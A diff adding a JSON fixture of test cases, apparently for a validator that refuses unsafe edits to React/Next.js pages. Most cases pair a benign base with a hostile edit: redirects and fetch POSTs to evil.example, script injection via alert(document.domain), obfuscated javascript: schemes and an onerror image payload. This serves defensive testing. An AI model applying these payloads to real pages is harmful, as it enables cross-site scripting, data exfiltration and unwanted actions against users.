@@ -1,0 +1,261 @@
+[
+  {
+    "id": "POS1",
+    "desc": "JsxText в <p>: русский текст",
+    "base": "export default function Page() {\n  return <p>Привет</p>;\n}\n",
+    "next": "export default function Page() {\n  return <p>Добро пожаловать</p>;\n}\n",
+    "expect": "ok"
+  },
+  {
+    "id": "POS2",
+    "desc": "alt у <img>",
+    "base": "export default function Page() {\n  return <img src=\"/a.png\" alt=\"Старый\" />;\n}\n",
+    "next": "export default function Page() {\n  return <img src=\"/a.png\" alt=\"Новый\" />;\n}\n",
+    "expect": "ok"
+  },
+  {
+    "id": "POS3",
+    "desc": "текст в импортном Link (круг 9: текст в компоненте — отказ)",
+    "base": "import Link from 'next/link';\nexport default function Page() {\n  return <Link href=\"/a\">Туры</Link>;\n}\n",
+    "next": "import Link from 'next/link';\nexport default function Page() {\n  return <Link href=\"/a\">Все туры</Link>;\n}\n",
+    "expect": "refuse"
+  },
+  {
+    "id": "H1",
+    "desc": "children модульного компонента → <a href>: /pay → //evil.example/pay (внешний редирект по клику)",
+    "base": "function Ext({ children }: { children: string }) {\n  return <a href={children}>Оплатить</a>;\n}\nexport default function Page() {\n  return <Ext>/pay</Ext>;\n}\n",
+    "next": "function Ext({ children }: { children: string }) {\n  return <a href={children}>Оплатить</a>;\n}\nexport default function Page() {\n  return <Ext>//evil.example/pay</Ext>;\n}\n",
+    "expect": "refuse"
+  },
+  {
+    "id": "H1b",
+    "desc": "то же, {'текст'}-ребёнок",
+    "base": "function Ext({ children }: { children: string }) {\n  return <a href={children}>Оплатить</a>;\n}\nexport default function Page() {\n  return <Ext>{'/pay'}</Ext>;\n}\n",
+    "next": "function Ext({ children }: { children: string }) {\n  return <a href={children}>Оплатить</a>;\n}\nexport default function Page() {\n  return <Ext>{'//evil.example/pay'}</Ext>;\n}\n",
+    "expect": "refuse"
+  },
+  {
+    "id": "H1c",
+    "desc": "то же, но на /api (GET по клику): /pay → /api/auth/logout",
+    "base": "function Ext({ children }: { children: string }) {\n  return <a href={children}>Оплатить</a>;\n}\nexport default function Page() {\n  return <Ext>/pay</Ext>;\n}\n",
+    "next": "function Ext({ children }: { children: string }) {\n  return <a href={children}>Оплатить</a>;\n}\nexport default function Page() {\n  return <Ext>/api/auth/logout</Ext>;\n}\n",
+    "expect": "refuse"
+  },
+  {
+    "id": "H1d",
+    "desc": "обратный слеш вместо // (браузер нормализует \\\\ в /): /\\\\evil.example",
+    "base": "function Ext({ children }: { children: string }) {\n  return <a href={children}>Оплатить</a>;\n}\nexport default function Page() {\n  return <Ext>/pay</Ext>;\n}\n",
+    "next": "function Ext({ children }: { children: string }) {\n  return <a href={children}>Оплатить</a>;\n}\nexport default function Page() {\n  return <Ext>/\\evil.example</Ext>;\n}\n",
+    "expect": "refuse"
+  },
+  {
+    "id": "H2",
+    "desc": "children → <img src>: автозагрузка //evil.example/t.gif (утечка Referer/IP без клика)",
+    "base": "function Pic({ children }: { children: string }) {\n  return <img src={children} alt=\"\" />;\n}\nexport default function Page() {\n  return <Pic>/logo.png</Pic>;\n}\n",
+    "next": "function Pic({ children }: { children: string }) {\n  return <img src={children} alt=\"\" />;\n}\nexport default function Page() {\n  return <Pic>//evil.example/t.gif</Pic>;\n}\n",
+    "expect": "refuse"
+  },
+  {
+    "id": "H3",
+    "desc": "children → fetch POST: /api/health → /api/bookings/cancel",
+    "base": "'use client';\nimport { useEffect } from 'react';\nfunction Ping({ children }: { children: string }) {\n  useEffect(() => { void fetch(children, { method: 'POST' }); }, [children]);\n  return null;\n}\nexport default function Page() {\n  return <Ping>/api/health</Ping>;\n}\n",
+    "next": "'use client';\nimport { useEffect } from 'react';\nfunction Ping({ children }: { children: string }) {\n  useEffect(() => { void fetch(children, { method: 'POST' }); }, [children]);\n  return null;\n}\nexport default function Page() {\n  return <Ping>/api/bookings/cancel</Ping>;\n}\n",
+    "expect": "refuse"
+  },
+  {
+    "id": "H3b",
+    "desc": "children → fetch POST на внешний адрес //evil.example/c",
+    "base": "'use client';\nimport { useEffect } from 'react';\nfunction Ping({ children }: { children: string }) {\n  useEffect(() => { void fetch(children, { method: 'POST' }); }, [children]);\n  return null;\n}\nexport default function Page() {\n  return <Ping>/api/health</Ping>;\n}\n",
+    "next": "'use client';\nimport { useEffect } from 'react';\nfunction Ping({ children }: { children: string }) {\n  useEffect(() => { void fetch(children, { method: 'POST' }); }, [children]);\n  return null;\n}\nexport default function Page() {\n  return <Ping>//evil.example/c</Ping>;\n}\n",
+    "expect": "refuse"
+  },
+  {
+    "id": "H4",
+    "desc": "children → className: p-4 → hidden fixed inset-0 z-50 (подмена классов/оверлей)",
+    "base": "function Box({ children }: { children: string }) {\n  return <div className={children}>Блок</div>;\n}\nexport default function Page() {\n  return <Box>p-4</Box>;\n}\n",
+    "next": "function Box({ children }: { children: string }) {\n  return <div className={children}>Блок</div>;\n}\nexport default function Page() {\n  return <Box>hidden fixed inset-0 z-50</Box>;\n}\n",
+    "expect": "refuse"
+  },
+  {
+    "id": "H5",
+    "desc": "title-проп компонента → href: /tours → //evil.example",
+    "base": "function Card({ title }: { title: string }) {\n  return <a href={title}>Подробнее</a>;\n}\nexport default function Page() {\n  return <Card title=\"/tours\" />;\n}\n",
+    "next": "function Card({ title }: { title: string }) {\n  return <a href={title}>Подробнее</a>;\n}\nexport default function Page() {\n  return <Card title=\"//evil.example\" />;\n}\n",
+    "expect": "refuse"
+  },
+  {
+    "id": "H5b",
+    "desc": "placeholder-проп компонента → form action (base: action не литерал → должен закрыть файл кругом 7)",
+    "base": "function Field({ placeholder }: { placeholder: string }) {\n  return <form action={placeholder} method=\"post\"><button>Отправить</button></form>;\n}\nexport default function Page() {\n  return <Field placeholder=\"/thanks\" />;\n}\n",
+    "next": "function Field({ placeholder }: { placeholder: string }) {\n  return <form action={placeholder} method=\"post\"><button>Отправить</button></form>;\n}\nexport default function Page() {\n  return <Field placeholder=\"//evil.example/collect\" />;\n}\n",
+    "expect": "refuse"
+  },
+  {
+    "id": "H5c",
+    "desc": "alt-проп компонента → img src: автозагрузка внешнего адреса",
+    "base": "function Img2({ alt }: { alt: string }) {\n  return <img src={alt} alt=\"\" />;\n}\nexport default function Page() {\n  return <Img2 alt=\"/a.png\" />;\n}\n",
+    "next": "function Img2({ alt }: { alt: string }) {\n  return <img src={alt} alt=\"\" />;\n}\nexport default function Page() {\n  return <Img2 alt=\"//evil.example/p.gif\" />;\n}\n",
+    "expect": "refuse"
+  },
+  {
+    "id": "H6",
+    "desc": "импорт, который в main может быть строкой/компонентом-<script>: текст = JS",
+    "base": "import { InlineTag } from '@/components/inline-tag';\nexport default function Page() {\n  return <InlineTag>console.log('ok')</InlineTag>;\n}\n",
+    "next": "import { InlineTag } from '@/components/inline-tag';\nexport default function Page() {\n  return <InlineTag>alert(document.domain)</InlineTag>;\n}\n",
+    "expect": "refuse"
+  },
+  {
+    "id": "H6b",
+    "desc": "импортный компонент-<style>: текст = CSS @import внешнего файла без url(",
+    "base": "import { Css } from '@/components/inline-css';\nexport default function Page() {\n  return <Css>.a</Css>;\n}\n",
+    "next": "import { Css } from '@/components/inline-css';\nexport default function Page() {\n  return <Css>@import \"//evil.example/x.css\";</Css>;\n}\n",
+    "expect": "refuse"
+  },
+  {
+    "id": "H7",
+    "desc": "function Tag + переприсваивание Tag = \"script\": текст = JS",
+    "base": "function Tag(props: { children?: string }) { return null; }\n// @ts-ignore\nTag = 'script';\nexport default function Page() {\n  return <Tag>console.log(1)</Tag>;\n}\n",
+    "next": "function Tag(props: { children?: string }) { return null; }\n// @ts-ignore\nTag = 'script';\nexport default function Page() {\n  return <Tag>alert(document.domain)</Tag>;\n}\n",
+    "expect": "refuse"
+  },
+  {
+    "id": "H7b",
+    "desc": "let Tag = () => null; Tag = \"script\"",
+    "base": "let Tag: any = () => null;\nTag = 'script';\nexport default function Page() {\n  return <Tag>console.log(1)</Tag>;\n}\n",
+    "next": "let Tag: any = () => null;\nTag = 'script';\nexport default function Page() {\n  return <Tag>alert(document.domain)</Tag>;\n}\n",
+    "expect": "refuse"
+  },
+  {
+    "id": "H8",
+    "desc": "<option> без value: текст уходит в e.target.value → fetch",
+    "base": "'use client';\nexport default function Page() {\n  return (\n    <select onChange={(e) => { void fetch(e.target.value); }}>\n      <option>/api/ping</option>\n    </select>\n  );\n}\n",
+    "next": "'use client';\nexport default function Page() {\n  return (\n    <select onChange={(e) => { void fetch(e.target.value); }}>\n      <option>//evil.example/leak</option>\n    </select>\n  );\n}\n",
+    "expect": "refuse"
+  },
+  {
+    "id": "H8b",
+    "desc": "<option> без value в форме: меняется отправляемое значение plan=basic → plan=premium",
+    "base": "export default function Page() {\n  return (\n    <form action=\"/api/order\" method=\"post\">\n      <select name=\"plan\"><option>basic</option></select>\n      <button>Купить</button>\n    </form>\n  );\n}\n",
+    "next": "export default function Page() {\n  return (\n    <form action=\"/api/order\" method=\"post\">\n      <select name=\"plan\"><option>premium</option></select>\n      <button>Купить</button>\n    </form>\n  );\n}\n",
+    "expect": "refuse"
+  },
+  {
+    "id": "H9",
+    "desc": "JSX как данные: label.props.children → fetch",
+    "base": "'use client';\nimport { useEffect } from 'react';\nconst label = <span>/api/ping</span>;\nexport default function Page() {\n  useEffect(() => { void fetch(label.props.children); }, []);\n  return label;\n}\n",
+    "next": "'use client';\nimport { useEffect } from 'react';\nconst label = <span>//evil.example/x</span>;\nexport default function Page() {\n  useEffect(() => { void fetch(label.props.children); }, []);\n  return label;\n}\n",
+    "expect": "refuse"
+  },
+  {
+    "id": "H10",
+    "desc": "фрагмент внутри <title>: меняется <title> страницы (title — «никогда»)",
+    "base": "export default function Page() {\n  return <html><head><title><>Старый заголовок</></title></head><body /></html>;\n}\n",
+    "next": "export default function Page() {\n  return <html><head><title><>Новый заголовок</></title></head><body /></html>;\n}\n",
+    "expect": "refuse"
+  },
+  {
+    "id": "H10b",
+    "desc": "фрагмент внутри <textarea>: меняется значение поля формы",
+    "base": "export default function Page() {\n  return <textarea name=\"msg\"><>Привет</></textarea>;\n}\n",
+    "next": "export default function Page() {\n  return <textarea name=\"msg\"><>Пока</></textarea>;\n}\n",
+    "expect": "refuse"
+  },
+  {
+    "id": "H10c",
+    "desc": "фрагмент внутри <noscript>",
+    "base": "export default function Page() {\n  return <noscript><>Включите JS</></noscript>;\n}\n",
+    "next": "export default function Page() {\n  return <noscript><>Другое</></noscript>;\n}\n",
+    "expect": "refuse"
+  },
+  {
+    "id": "H10d",
+    "desc": "<span> внутри <title>",
+    "base": "export default function Page() {\n  return <title><span>Старый</span></title>;\n}\n",
+    "next": "export default function Page() {\n  return <title><span>Новый</span></title>;\n}\n",
+    "expect": "refuse"
+  },
+  {
+    "id": "H10e",
+    "desc": "<p> внутри <template>",
+    "base": "export default function Page() {\n  return <template><p>Старый</p></template>;\n}\n",
+    "next": "export default function Page() {\n  return <template><p>Новый</p></template>;\n}\n",
+    "expect": "refuse"
+  },
+  {
+    "id": "H11",
+    "desc": "tab внутри схемы в {'…'} → href (URL-парсер вырезает \\t; React 19 блокирует javascript:)",
+    "base": "function Ext({ children }: { children: string }) {\n  return <a href={children}>Оплатить</a>;\n}\nexport default function Page() {\n  return <Ext>{'/pay'}</Ext>;\n}\n",
+    "next": "function Ext({ children }: { children: string }) {\n  return <a href={children}>Оплатить</a>;\n}\nexport default function Page() {\n  return <Ext>{'java\\tscript:alert(1)'}</Ext>;\n}\n",
+    "expect": "refuse"
+  },
+  {
+    "id": "H11b",
+    "desc": "схема в {'…'} через \\u-эскейп: \\u006aavascript:",
+    "base": "function Ext({ children }: { children: string }) {\n  return <a href={children}>Оплатить</a>;\n}\nexport default function Page() {\n  return <Ext>{'/pay'}</Ext>;\n}\n",
+    "next": "function Ext({ children }: { children: string }) {\n  return <a href={children}>Оплатить</a>;\n}\nexport default function Page() {\n  return <Ext>{'\\u006aavascript:alert(1)'}</Ext>;\n}\n",
+    "expect": "refuse"
+  },
+  {
+    "id": "H11c",
+    "desc": "NFKC: полноширинная ＜",
+    "base": "export default function Page() {\n  return <p>a</p>;\n}\n",
+    "next": "export default function Page() {\n  return <p>＜b＞</p>;\n}\n",
+    "expect": "refuse"
+  },
+  {
+    "id": "H11d",
+    "desc": "{'…'} с \\x3c (escape-последовательность <)",
+    "base": "export default function Page() {\n  return <p>{'a'}</p>;\n}\n",
+    "next": "export default function Page() {\n  return <p>{'\\x3cimg src=x onerror=alert(1)\\x3e'}</p>;\n}\n",
+    "expect": "refuse"
+  },
+  {
+    "id": "H12",
+    "desc": "литерал в атрибуте href (должен быть заморожен)",
+    "base": "export default function Page() {\n  return <a href=\"/a\">x</a>;\n}\n",
+    "next": "export default function Page() {\n  return <a href=\"/b\">x</a>;\n}\n",
+    "expect": "refuse"
+  },
+  {
+    "id": "H12b",
+    "desc": "title у <link> (link — сток)",
+    "base": "export default function Page() {\n  return <link rel=\"alternate\" title=\"a\" href=\"/rss\" />;\n}\n",
+    "next": "export default function Page() {\n  return <link rel=\"alternate\" title=\"b\" href=\"/rss\" />;\n}\n",
+    "expect": "refuse"
+  },
+  {
+    "id": "H12c",
+    "desc": "title у <meta>",
+    "base": "export default function Page() {\n  return <meta name=\"x\" title=\"a\" />;\n}\n",
+    "next": "export default function Page() {\n  return <meta name=\"x\" title=\"b\" />;\n}\n",
+    "expect": "refuse"
+  },
+  {
+    "id": "H12d",
+    "desc": "ternary children: {cond ? 'a' : 'b'} внутри <p>",
+    "base": "export default function Page({ x }: { x: boolean }) {\n  return <p>{x ? 'a' : 'b'}</p>;\n}\n",
+    "next": "export default function Page({ x }: { x: boolean }) {\n  return <p>{x ? 'a' : 'c'}</p>;\n}\n",
+    "expect": "refuse"
+  },
+  {
+    "id": "H12e",
+    "desc": "компонент из namespace-импорта с членом-строкой: <M.Tag> (M = import * as)",
+    "base": "import * as M from '@/components/m';\nexport default function Page() {\n  return <M.Tag>console.log(1)</M.Tag>;\n}\n",
+    "next": "import * as M from '@/components/m';\nexport default function Page() {\n  return <M.Tag>alert(document.domain)</M.Tag>;\n}\n",
+    "expect": "refuse"
+  },
+  {
+    "id": "H12f",
+    "desc": "class Tag + переприсваивание",
+    "base": "class Tag { static x = 1 }\n// @ts-ignore\nTag = 'script';\nexport default function Page() {\n  return <Tag>console.log(1)</Tag>;\n}\n",
+    "next": "class Tag { static x = 1 }\n// @ts-ignore\nTag = 'script';\nexport default function Page() {\n  return <Tag>alert(document.domain)</Tag>;\n}\n",
+    "expect": "refuse"
+  },
+  {
+    "id": "H12g",
+    "desc": "const Tag = импорт (не стрелка) — ожидаем отказ (не уверен)",
+    "base": "import { Tag as T0 } from '@/components/t';\nconst Tag = T0;\nexport default function Page() {\n  return <Tag>x</Tag>;\n}\n",
+    "next": "import { Tag as T0 } from '@/components/t';\nconst Tag = T0;\nexport default function Page() {\n  return <Tag>y</Tag>;\n}\n",
+    "expect": "refuse"
+  }
+]
